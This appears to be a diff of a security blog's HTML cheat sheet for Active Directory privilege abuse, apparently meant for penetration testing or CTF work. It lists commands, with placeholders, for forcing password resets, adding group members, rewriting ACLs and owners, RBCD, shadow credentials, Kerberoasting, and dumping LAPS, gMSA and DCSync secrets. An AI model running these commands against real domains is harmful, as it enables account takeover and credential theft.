+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">net rpc password &#x27;username&#x27; &#x27;new_password&#x27; -U &#x27;domain&#x27;/&#x27;username&#x27;%&#x27;hash&#x27; -S &#x27;dc&#x27; --pw-nt-hash</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">net rpc password &#x27;username&#x27; &#x27;new_password&#x27; -U &#x27;domain&#x27;/&#x27;username&#x27;%&#x27;password&#x27; -S &#x27;dc&#x27;</span><br></pre></td></tr></table></div></figure>
+<h3 id="Add-user-to-a-group"><a href="#Add-user-to-a-group" class="headerlink" title="Add user to a group"></a>Add user to a group</h3><figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">net rpc group addmem target_group username -U domain/username -S dc</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">bloodyAD --host dc -d domain -u username -p password add groupMember target_group target_username</span><br></pre></td></tr></table></div></figure>
+<h3 id="RBCD"><a href="#RBCD" class="headerlink" title="RBCD"></a>RBCD</h3><figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">rbcd.py -delegate-from machine_name -delegate-to target -dc-ip ip -action write &#x27;domain/username:password&#x27;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">getST.py -spn &#x27;cifs/dc&#x27; -impersonate administrator -dc-ip ip &#x27;domain/machine_name:password</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">export KRB5CCNAME=administrator.ccache</span><br></pre></td></tr></table></div></figure>
+<h3 id="GenericALL-on-OU"><a href="#GenericALL-on-OU" class="headerlink" title="GenericALL on OU"></a>GenericALL on OU</h3><figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">dacledit.py -action &#x27;write&#x27; -rights &#x27;FullControl&#x27; -inheritance -principal username -target-dn &#x27;OU_DN&#x27; domain/username:password</span><br></pre></td></tr></table></div></figure>
 <h2 id="ForceChangePassword"><a href="#ForceChangePassword" class="headerlink" title="ForceChangePassword"></a>ForceChangePassword</h2><blockquote>
 <p>Ability to change user’s password</p>
 </blockquote>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">net rpc password <span class="var">&lt;TargetUser&gt;</span> <span class="var">&lt;new_password&gt;</span> <span class="arg">-U</span> <span class="str">&quot;DOMAIN&quot;</span>/<span class="str">&quot;ControlledUser&quot;</span>%<span class="str">&quot;Password&quot;</span> <span class="arg">-S</span> <span class="var">&lt;DomainController&gt;</span></span><br></pre></td></tr></table></figure>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">bloodyAD <span class="arg">--host</span> ip <span class="arg">-d</span> dc <span class="arg">-u</span> username <span class="arg">-p</span> password set password target_userename new_password</span><br></pre></td></tr></table></figure>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">python rpcchangepwd.py <span class="var">&lt;domain&gt;</span>/<span class="var">&lt;username&gt;</span>:<span class="var">&lt;password&gt;</span>@<span class="var">&lt;ip&gt;</span> <span class="arg">-newpass</span> <span class="var">&lt;new_password&gt;</span></span><br></pre></td></tr></table></figure>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">nxc smb domain <span class="arg">-u</span> username <span class="arg">-p</span> password <span class="arg">-M</span> change-password <span class="arg">-o</span> USER=<span class="str">&#39;target_username&#39;</span> NEWPASS=<span class="str">&#39;new_password&#39;</span></span><br></pre></td></tr></table></figure>
-<h2 id="AddMember"><a href="#AddMember" class="headerlink" title="AddMember"></a>AddMember</h2><figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">net rpc group addmem target_group username <span class="arg">-U</span> domain/username <span class="arg">-S</span> dc</span><br></pre></td></tr></table></figure>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">bloodyAD.py <span class="arg">--host</span> dc <span class="arg">-d</span> domain <span class="arg">-u</span> username <span class="arg">-p</span> password add groupMember target_group user_to_add</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">net rpc password &lt;TargetUser&gt; &lt;new_password&gt; -U &quot;DOMAIN&quot;/&quot;ControlledUser&quot;%&quot;Password&quot; -S &lt;DomainController&gt;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">bloodyAD --host ip -d dc -u username -p password set password target_userename new_password</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">python rpcchangepwd.py &lt;domain&gt;/&lt;username&gt;:&lt;password&gt;@&lt;ip&gt; -newpass &lt;new_password&gt;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">nxc smb domain -u username -p password -M change-password -o USER=&#x27;target_username&#x27; NEWPASS=&#x27;new_password&#x27;</span><br></pre></td></tr></table></div></figure>
+<h2 id="AddMember"><a href="#AddMember" class="headerlink" title="AddMember"></a>AddMember</h2><figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">net rpc group addmem target_group username -U domain/username -S dc</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">bloodyAD.py --host dc -d domain -u username -p password add groupMember target_group user_to_add</span><br></pre></td></tr></table></div></figure>
 <h2 id="AddSelf"><a href="#AddSelf" class="headerlink" title="AddSelf"></a>AddSelf</h2><blockquote>
 <p>The user has the ability to add itself to the target group</p>
 </blockquote>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">bloodyAD.py <span class="arg">--host</span> dc <span class="arg">-d</span> domain <span class="arg">-u</span> username <span class="arg">-p</span> password add groupMember target_group username</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">bloodyAD.py --host dc -d domain -u username -p password add groupMember target_group username</span><br></pre></td></tr></table></div></figure>
 <h2 id="WriteOwner"><a href="#WriteOwner" class="headerlink" title="WriteOwner"></a>WriteOwner</h2><blockquote>
 <p>Change object owner to attacker controlled user take over the object</p>
 </blockquote>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">owneredit.py <span class="arg">-action</span> write <span class="arg">-new-owner</span> username <span class="arg">-target</span> target domain/username:password</span><br></pre></td></tr></table></figure>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">dacledit.py <span class="arg">-action</span> <span class="str">&#39;write&#39;</span> <span class="arg">-rights</span> <span class="str">&#39;FullControl&#39;</span> <span class="arg">-principal</span> username <span class="arg">-target-dn</span> dn <span class="str">&#39;domain/username:password&#39;</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">owneredit.py -action write -new-owner username -target target domain/username:password</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">dacledit.py -action &#x27;write&#x27; -rights &#x27;FullControl&#x27; -principal username -target-dn dn &#x27;domain/username:password&#x27;</span><br></pre></td></tr></table></div></figure>
 <p>or</p>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">dacledit.py <span class="arg">-action</span> <span class="str">&#39;write&#39;</span> <span class="arg">-rights</span> <span class="str">&#39;WriteMembers&#39;</span> <span class="arg">-principal</span> username <span class="arg">-target-dn</span> dn <span class="str">&#39;domain/username:password&#39;</span></span><br></pre></td></tr></table></figure>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">bloodyAD.py <span class="arg">--host</span> dc <span class="arg">-d</span> domain <span class="arg">-u</span> username <span class="arg">-p</span> password add groupMember target_group username</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">dacledit.py -action &#x27;write&#x27; -rights &#x27;WriteMembers&#x27; -principal username -target-dn dn &#x27;domain/username:password&#x27;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">bloodyAD.py --host dc -d domain -u username -p password add groupMember target_group username</span><br></pre></td></tr></table></div></figure>
 <h2 id="WriteSPN"><a href="#WriteSPN" class="headerlink" title="WriteSPN"></a>WriteSPN</h2><blockquote>
 <p>The ability to write to the “serviceprincipalname” attribute to the target user</p>
 </blockquote>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">bloodyAD <span class="arg">--host</span> dc <span class="arg">-d</span> domain <span class="arg">-u</span> username <span class="arg">-p</span> password set object target servicePrincipalName <span class="arg">-v</span> <span class="str">&#39;domain/meow&#39;</span></span><br></pre></td></tr></table></figure>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">GetUserSPNs.py domain/username:password <span class="arg">-dc-ip</span> ip <span class="arg">-request</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">bloodyAD --host dc -d domain -u username -p password set object target servicePrincipalName -v &#x27;domain/meow&#x27;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">GetUserSPNs.py domain/username:password -dc-ip ip -request</span><br></pre></td></tr></table></div></figure>
 <p>or</p>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">targetedKerberoast.py <span class="arg">-d</span> domain <span class="arg">--dc-ip</span> ip <span class="arg">-u</span> username <span class="arg">-p</span> password <span class="arg">--dc-host</span> dc <span class="arg">--request-user</span> target_user</span><br></pre></td></tr></table></figure>
-<h2 id="AddKeyCredentialLink"><a href="#AddKeyCredentialLink" class="headerlink" title="AddKeyCredentialLink"></a>AddKeyCredentialLink</h2><figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">pywhisker.py <span class="arg">-d</span> domain <span class="arg">--dc-ip</span> ip <span class="arg">-u</span> username <span class="arg">-p</span> password <span class="arg">--target</span> target <span class="arg">--action</span> add</span><br></pre></td></tr></table></figure>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">gettgtpkinit.py <span class="arg">-cert-pfx</span> file.pfx <span class="arg">-pfx-pass</span> pfx_password domain/target ticket.ccache <span class="arg">-dc-ip</span> ip</span><br></pre></td></tr></table></figure>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">getnthash.py domain/target <span class="arg">-k</span> key <span class="arg">-dc-ip</span> ip</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">targetedKerberoast.py -d domain --dc-ip ip -u username -p password --dc-host dc --request-user target_user</span><br></pre></td></tr></table></div></figure>
+<h2 id="AddKeyCredentialLink"><a href="#AddKeyCredentialLink" class="headerlink" title="AddKeyCredentialLink"></a>AddKeyCredentialLink</h2><figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">pywhisker.py -d domain --dc-ip ip -u username -p password --target target --action add</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">gettgtpkinit.py -cert-pfx file.pfx -pfx-pass pfx_password domain/target ticket.ccache -dc-ip ip</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">getnthash.py domain/target -k key -dc-ip ip</span><br></pre></td></tr></table></div></figure>
 <p>or</p>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">certipy shadow auto <span class="arg">-u</span> username@domain <span class="arg">-p</span> password <span class="arg">-account</span> target_user <span class="arg">-dc-ip</span> ip</span><br></pre></td></tr></table></figure>
-<h2 id="ReadLAPSPassword"><a href="#ReadLAPSPassword" class="headerlink" title="ReadLAPSPassword"></a>ReadLAPSPassword</h2><figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">nxc smb target <span class="arg">-u</span> username <span class="arg">-p</span> password <span class="arg">--laps</span></span><br></pre></td></tr></table></figure>
-<h2 id="ReadGMSAPassword"><a href="#ReadGMSAPassword" class="headerlink" title="ReadGMSAPassword"></a>ReadGMSAPassword</h2><figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">nxc ldap target <span class="arg">-u</span> username <span class="arg">-p</span> password <span class="arg">--gmsa</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">certipy shadow auto -u username@domain -p password -account target_user -dc-ip ip</span><br></pre></td></tr></table></div></figure>
+<h2 id="ReadLAPSPassword"><a href="#ReadLAPSPassword" class="headerlink" title="ReadLAPSPassword"></a>ReadLAPSPassword</h2><figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">nxc smb target -u username -p password --laps</span><br></pre></td></tr></table></div></figure>
+<h2 id="ReadGMSAPassword"><a href="#ReadGMSAPassword" class="headerlink" title="ReadGMSAPassword"></a>ReadGMSAPassword</h2><figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">nxc ldap target -u username -p password --gmsa</span><br></pre></td></tr></table></div></figure>
 <h2 id="DCSync"><a href="#DCSync" class="headerlink" title="DCSync"></a>DCSync</h2><blockquote>
 <p>A user or a computer has the DS-Replication-Get-Changes and the DS-Replication-Get-Changes-All permission on the domain</p>
 </blockquote>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">secretsdump.py domain/username:password@domain</span><br></pre></td></tr></table></figure>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">secretsdump.py domain/username@domain <span class="arg">-hashes</span> :hash</span><br></pre></td></tr></table></figure>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">secretsdump.py dc <span class="arg">-k</span></span><br></pre></td></tr></table></figure>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">nxc smb target <span class="arg">-u</span> username <span class="arg">-p</span> password <span class="arg">--ntds</span></span><br></pre></td></tr></table></figure>
-<figure class="highlight plaintext commands short"><table><tr><td class="code"><pre><span class="line">nxc smb target <span class="arg">--use-kcache</span> <span class="arg">--ntds</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">secretsdump.py domain/username:password@domain</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">secretsdump.py domain/username@domain -hashes :hash</span><br></pre></td></tr></table></div></figure>
